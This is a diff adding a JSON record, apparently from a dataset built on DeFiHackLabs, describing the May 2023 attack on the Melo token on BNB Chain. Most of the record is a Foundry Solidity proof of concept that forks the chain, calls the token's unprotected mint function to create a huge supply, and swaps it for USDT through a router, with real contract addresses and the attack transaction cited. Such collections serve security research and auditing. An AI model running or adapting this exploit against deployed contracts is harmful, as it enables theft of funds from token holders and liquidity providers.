@@ -1,0 +1,26 @@
+{
+  "id": "defihack_20230501_melo",
+  "slug": "melo_smartcontractvu",
+  "vuln_type": "Smart-Contract-Vulnerability",
+  "protocol_name": "Melo",
+  "attack_date": "2023-05-01",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "Melo - Smart-Contract-Vulnerability",
+  "poc_template": "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.10;\n\nimport \"forge-std/Test.sol\";\nimport \"./../interface.sol\";\n\n// @Analysis\n// https://twitter.com/peckshield/status/1654667621139349505\n// @TX\n// https://bscscan.com/tx/0x3f1973fe56de5ecd59a815d3b14741cf48385903b0ccfe248f7f10c2765061f7\n// @Summary\n// critical function lack of access control\n\ninterface IMEL is IERC20 {\n    function mint(address account, uint256 amount, string memory txId) external returns (bool);\n}\n\ncontract ContractTest is Test {\n    IMEL MEL = IMEL(0x9A1aEF8C9ADA4224aD774aFdaC07C24955C92a54);\n    IERC20 USDT = IERC20(0x55d398326f99059fF775485246999027B3197955);\n    Uni_Router_V2 Router = Uni_Router_V2(0x10ED43C718714eb63d5aA57B78B54704E256024E);\n    Uni_Pair_V2 Pair = Uni_Pair_V2(0x6a8C4448763C08aDEb80ADEbF7A29b9477Fa0628);\n\n    CheatCodes cheats = CheatCodes(0x7109709ECfa91a80626fF3989D68f67F5b1DD12D);\n\n    function setUp() public {\n        cheats.createSelectFork(\"bsc\", 27_960_445);\n    }\n\n    function testExploit() external {\n        uint256 mintAmount = MEL.balanceOf(address(Pair)) * 50;\n        MEL.mint(address(this), mintAmount, \"\");\n        MEL.approve(address(Router), mintAmount);\n        address[] memory path = new address[](2);\n        path[0] = address(MEL);\n        path[1] = address(USDT);\n        Router.swapExactTokensForTokensSupportingFeeOnTransferTokens(\n            mintAmount, 0, path, address(this), block.timestamp\n        );\n\n        emit log_named_decimal_uint(\n            \"Attacker USDT balance after exploit\", USDT.balanceOf(address(this)), USDT.decimals()\n        );\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiHackLabs",
+    "sol_path": "src/test/2023-05/Melo_exp.sol",
+    "is_unlisted": true,
+    "references": [
+      "https://twitter.com/peckshield/status/1654667621139349505",
+      "https://bscscan.com/tx/0x3f1973fe56de5ecd59a815d3b14741cf48385903b0ccfe248f7f10c2765061f7"
+    ]
+  }
+}
